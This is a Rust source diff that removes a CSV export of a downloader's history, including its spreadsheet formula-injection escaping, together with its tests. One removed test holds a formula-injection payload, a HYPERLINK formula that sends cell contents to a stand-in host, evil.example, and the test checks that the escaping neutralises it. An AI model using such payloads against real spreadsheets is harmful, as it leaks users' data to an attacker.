@@ -95,60 +95,6 @@ impl HistoryEntry {
     }
 }
 
-/// Rows for a CSV export of the history.
-pub fn history_to_csv(entries: &[HistoryEntry]) -> String {
-    let escape = |mut v: String| {
-        // (A spreadsheet would work out a title that begins like a formula.)
-        if v.starts_with(['=', '+', '-', '@', '\t', '\r']) {
-            v.insert(0, '\'');
-        }
-        if v.contains([',', '"', '\n', '\r']) {
-            format!("\"{}\"", v.replace('"', "\"\""))
-        } else {
-            v
-        }
-    };
-    let mut out = String::from(
-        "finished,title,creator,service,status,mode,posts,files_done,files_failed,files_skipped,bytes,folder\r\n",
-    );
-    for e in entries {
-        let finished = chrono::DateTime::from_timestamp_millis(e.finished_at)
-            .map(|d| d.to_rfc3339_opts(chrono::SecondsFormat::Millis, true))
-            .unwrap_or_default();
-        let row = [
-            finished,
-            e.title.clone(),
-            e.creator
-                .as_ref()
-                .map(|c| c.name.clone())
-                .unwrap_or_default(),
-            e.creator
-                .as_ref()
-                .map(|c| c.service.clone())
-                .unwrap_or_default(),
-            serde_json::to_value(e.status)
-                .unwrap()
-                .as_str()
-                .unwrap_or("")
-                .to_string(),
-            serde_json::to_value(e.mode)
-                .unwrap()
-                .as_str()
-                .unwrap_or("")
-                .to_string(),
-            e.post_count.to_string(),
-            e.files.done.to_string(),
-            e.files.failed.to_string(),
-            e.files.skipped.to_string(),
-            e.bytes.to_string(),
-            e.folder.clone(),
-        ];
-        out.push_str(&row.into_iter().map(escape).collect::<Vec<_>>().join(","));
-        out.push_str("\r\n");
-    }
-    out
-}
-
 pub const SEEN_LIMIT: usize = 300;
 
 #[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
@@ -596,16 +542,6 @@ mod tests {
     }
 
     #[test]
-    fn exports_csv() {
-        let mut e = HistoryEntry::sample("a", 0);
-        e.title = "Hello, \"World\"".into();
-        let csv = history_to_csv(&[e]);
-        assert!(csv.starts_with("finished,title"));
-        assert!(csv.contains("\"Hello, \"\"World\"\"\""));
-        assert!(csv.contains(",done,individual,"));
-    }
-
-    #[test]
     fn favorites_have_keys_and_urls() {
         let f = Favorite::post("s", "1", "9", "T", None, 0);
         assert_eq!(f.key, "p:s:1:9");
@@ -614,16 +550,6 @@ mod tests {
             Favorite::creator("s", "1", "C", 0).url(),
             "https://pawchive.pw/s/user/1"
         );
-    }
-
-    #[test]
-    fn a_table_of_the_history_holds_no_formulas() {
-        let mut entry = HistoryEntry::sample("a", 1);
-        entry.title = "=HYPERLINK(\"http://evil.example/?\"&A1,\"open\")".into();
-        let csv = history_to_csv(&[entry]);
-        let row = csv.split("\r\n").nth(1).unwrap();
-        let title = row.split_once(',').unwrap().1;
-        assert!(!title.trim_start_matches('"').starts_with('='), "{row}");
     }
 
     #[test]
